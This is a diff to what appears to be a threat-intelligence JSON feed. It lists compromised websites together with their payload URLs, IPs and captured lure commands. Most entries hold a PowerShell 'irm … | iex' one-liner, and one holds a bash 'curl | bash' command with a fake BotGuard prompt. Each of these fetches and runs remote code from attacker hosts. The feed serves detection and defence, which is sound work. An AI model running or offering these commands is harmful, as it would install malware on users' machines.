@@ -1,5 +1,99 @@
 [
   {
+    "UrlDomain": "www.mountainoaks.nl",
+    "DeliveryUrl": [
+      "workbrfr.com",
+      "lovezramexar.info",
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "185.104.29.110"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxnmiizb138g0oml4rlk9app",
+    "ScannedAt": "2026-12-14T18:46:05.027000+00:00"
+  },
+  {
+    "UrlDomain": "markazululoom.org",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "162.241.253.177"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxnmcilq13790omlwn51w7ug",
+    "ScannedAt": "2026-12-14T18:41:24.607000+00:00"
+  },
+  {
+    "UrlDomain": "dijabetzr.rs",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "212.200.255.42"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxnmc9as136m0omlp7hj33d3",
+    "ScannedAt": "2026-12-14T18:41:12.540000+00:00"
+  },
+  {
+    "UrlDomain": "newsletter.verimax.de",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "82.165.137.158"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxnmc0gv13640omlws9411b3",
+    "ScannedAt": "2026-12-14T18:41:01.109000+00:00"
+  },
+  {
     "UrlDomain": "m.betlike.site",
     "DeliveryUrl": [
       "sslyytocx22.cc"
@@ -9955,110 +10049,5 @@
     ],
     "ReportId": "cmxgj1w3o071r0omlfclbphpf",
     "ScannedAt": "2026-12-09T19:34:46.727000+00:00"
-  },
-  {
-    "UrlDomain": "www.binethgallery.com",
-    "DeliveryUrl": [
-      "umttlsche01.cc"
-    ],
-    "PayloadUrl": [
-      "https://umttlsche01.cc/cdn/sync/traffic?r=c3ca"
-    ],
-    "IP": [
-      "185.56.72.228"
-    ],
-    "Related": [
-      {
-        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=c3ca|iex",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://umttlsche01.cc/assets/vendor.min.js",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=c3ca|iex",
-    "ResolvedDownloadUrl": [
-      "https://umttlsche01.cc/cdn/sync/traffic?r=c3ca|iex"
-    ],
-    "ReportId": "cmxght2e506i70oml07ht29kw",
-    "ScannedAt": "2026-12-09T18:59:55.373000+00:00"
-  },
-  {
-    "UrlDomain": "christophebroquere.com",
-    "DeliveryUrl": [
-      "tyqkr10q.hurricanewoodwork.com"
-    ],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "195.114.26.170"
-    ],
-    "Related": [],
-    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'tyqkr10q[.]hurricanewoodwork[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxghsttp06h60omljff3nhfl",
-    "ScannedAt": "2026-12-09T18:59:44.274000+00:00"
-  },
-  {
-    "UrlDomain": "srbmultitech.com",
-    "DeliveryUrl": [
-      "reptllsch01.cc"
-    ],
-    "PayloadUrl": [
-      "https://reptllsch01.cc/cdn/sync/traffic?r=abdd"
-    ],
-    "IP": [
-      "98.129.229.66"
-    ],
-    "Related": [
-      {
-        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=abdd|iex",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=abdd|iex",
-    "ResolvedDownloadUrl": [
-      "https://reptllsch01.cc/cdn/sync/traffic?r=abdd|iex"
-    ],
-    "ReportId": "cmxghn11q06cc0omli5qdcsx2",
-    "ScannedAt": "2026-12-09T18:55:13.711000+00:00"
-  },
-  {
-    "UrlDomain": "www.harvest.today",
-    "DeliveryUrl": [
-      "reptllsch01.cc"
-    ],
-    "PayloadUrl": [
-      "https://reptllsch01.cc/cdn/sync/traffic?r=1270",
-      "https://www.harvest.today/",
-      "https://www.harvest.today/wp-content/uploads/2024/05/Harvest-Today-Harvest-Wall-with-plants.jpg",
-      "https://www.harvest.today/wp-content/uploads/2024/03/variety-of-greens-growing-from-the-Harvest-Wall.jpg",
-      "https://www.harvest.today/wp-content/uploads/2022/02/purple-asset.png",
-      "https://www.harvest.today/wp-content/uploads/2022/02/chartreuce-asset.png",
-      "https://www.harvest.today/wp-content/uploads/2022/03/empty-wall-ports-with-tatsoi-plant-growing-on-a-peat-cup.png",
-      "https://www.harvest.today/wp-content/uploads/2022/03/back-of-the-Harvest-Wall-and-a-mint-growing-on-a-peat-cup.png",
-      "https://www.harvest.today/wp-content/uploads/2022/03/Harvest-Wall-port-with-germinating-plants-and-a-basil-on-a-peat-cup.png",
-      "https://www.harvest.today/wp-content/uploads/2022/06/Harvest-Wall-produce.jpg",
-      "https://www.harvest.today/wp-content/uploads/2022/02/little-basil-growing-on-a-single-slot-of-the-Harvest-Wall.png",
-      "https://www.harvest.today/wp-content/uploads/2024/03/Harvest-Wall-panel-wall.jpg",
-      "https://www.harvest.today/wp-content/uploads/2022/01/basil-and-lettuce-on-harvest-wall.jpg"
-    ],
-    "IP": [
-      "141.193.213.10"
-    ],
-    "Related": [
-      {
-        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=1270|iex",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=1270|iex",
-    "ResolvedDownloadUrl": [
-      "https://reptllsch01.cc/cdn/sync/traffic?r=1270|iex"
-    ],
-    "ReportId": "cmxghg2ov069h0oml008gxq42",
-    "ScannedAt": "2026-12-09T18:49:49.196000+00:00"
   }
 ]
